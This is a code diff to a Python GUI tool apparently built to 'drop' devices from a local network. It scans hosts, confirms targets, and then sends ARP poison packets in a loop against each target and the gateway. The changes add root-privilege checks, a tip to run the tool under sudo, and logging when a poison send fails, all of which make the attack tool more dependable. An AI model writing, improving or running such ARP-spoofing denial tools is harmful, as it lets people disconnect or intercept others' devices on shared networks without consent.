@@ -146,12 +146,12 @@ class DropperGUI:
     def _scan_worker(self, cidr):
         try:
             hosts = core.scan_network(cidr)
-        except SystemExit as e:
-            self._log(str(e)); self._set_status("scapy missing")
-            self.root.after(0, lambda: self.scan_btn.configure(state="normal")); return
         except Exception as e:
             self._log(f"Scan error: {e}"); self._set_status("Scan failed")
             self.root.after(0, lambda: self.scan_btn.configure(state="normal")); return
+        if sys.platform.startswith("linux") and not core.arp_privileges_available():
+            self._log("Scan used ping + neighbor table (no root). "
+                      "To drop devices, run: sudo -E python3 gui.py")
         for h in hosts:
             h["vendor"] = core.lookup_vendor(h["mac"])
         core.resolve_hostnames(hosts)
@@ -196,6 +196,12 @@ class DropperGUI:
             targets.append({"ip": ip, "mac": mac})
         if not targets:
             return
+        if sys.platform.startswith("linux") and not core.arp_privileges_available():
+            messagebox.showerror(
+                "Root required",
+                core.linux_privilege_hint(),
+            )
+            return
         names = "\n".join(f"   {t['ip']}   {t['mac']}" for t in targets)
         if not messagebox.askyesno("Confirm", f"Drop these {len(targets)} device(s)?\n\n{names}"):
             return
@@ -223,13 +229,16 @@ class DropperGUI:
         self._log(f"Gateway {gw_ip} ({gw_mac}) — dropping {len(targets)} device(s).")
         self._set_status(f"Dropping {len(targets)} device(s) ...")
         rounds = 0
+        send_error = None
         try:
             while not self.stop_event.is_set():
                 for t in targets:
                     try:
                         core._poison(t["ip"], t["mac"], gw_ip, gw_mac)
-                    except Exception:
-                        pass
+                    except Exception as e:
+                        if send_error is None:
+                            send_error = str(e)
+                            self._log(f"Drop send failed: {e}")
                 rounds += 1
                 if rounds % 15 == 0:
                     self._log(f"{rounds} poison rounds sent, still dropping")
